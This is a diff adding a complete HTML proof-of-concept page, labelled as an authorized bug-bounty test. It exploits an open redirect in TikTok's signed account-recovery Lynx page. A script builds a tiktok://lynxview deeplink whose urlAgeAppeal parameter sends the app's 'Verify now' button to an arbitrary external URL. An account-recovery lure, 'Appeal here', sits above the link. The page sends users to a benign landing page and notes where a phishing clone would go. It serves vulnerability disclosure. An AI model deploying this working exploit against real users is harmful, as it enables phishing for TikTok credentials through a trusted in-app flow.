@@ -1,0 +1,41 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Open-Redirect PoC (authorized test)</title>
+<style>
+  body{font:16px/1.5 system-ui,sans-serif;margin:0;background:#faf7f5;color:#111}
+  .banner{background:#111;color:#fff;padding:14px 18px;font-size:13px}
+  .wrap{max-width:560px;margin:0 auto;padding:28px 22px}
+  .card{background:#fff;border:1px solid #eee;border-radius:14px;padding:26px 22px;margin-top:18px;box-shadow:0 2px 14px rgba(0,0,0,.05)}
+  h1{font-size:24px;margin:0 0 6px}
+  .lure{font-size:20px;margin:20px 0 8px}
+  a.go{display:inline-block;margin-top:10px;font-size:22px;font-weight:700;color:#fe2c55;text-decoration:underline}
+  code{background:#f1f1f1;padding:2px 6px;border-radius:5px;font-size:12px;word-break:break-all}
+  .note{font-size:12px;color:#777;margin-top:22px}
+</style>
+</head>
+<body>
+<div class="banner">Security proof-of-concept — authorized bug-bounty test. Not affiliated with or endorsed by TikTok/ByteDance. Collects no data.</div>
+<div class="wrap">
+  <div class="card">
+    <h1>Open-redirect PoC</h1>
+    <p>Demonstrates that TikTok's signed "Recover account" Lynx page opens an attacker-supplied URL via <code>app.openBrowser</code> with no host check.</p>
+    <p class="lure">Do you want to recover your TikTok account?</p>
+    <a class="go" id="go" href="#">Appeal here →</a>
+    <p class="note">On tap: launches <code>tiktok://lynxview</code> → the real signed Recover-account page → "Verify now" opens the external browser on this PoC's benign landing page (where a real attacker would place a phishing clone).</p>
+    <p class="note">Deeplink fired: <code id="dl"></code></p>
+  </div>
+</div>
+<script>
+  var base = location.href.replace(/[^/]*$/, '');
+  var redir = base + 'landed.html';
+  var dl = 'tiktok://lynxview?channel=fe_kids_mode_lynx&bundle=kids-age-appeal/template.js'
+         + '&dynamic=1&use_spark=1&urlAgeAppeal=' + encodeURIComponent(redir);
+  var a = document.getElementById('go');
+  a.href = dl;
+  document.getElementById('dl').textContent = dl;
+</script>
+</body>
+</html>
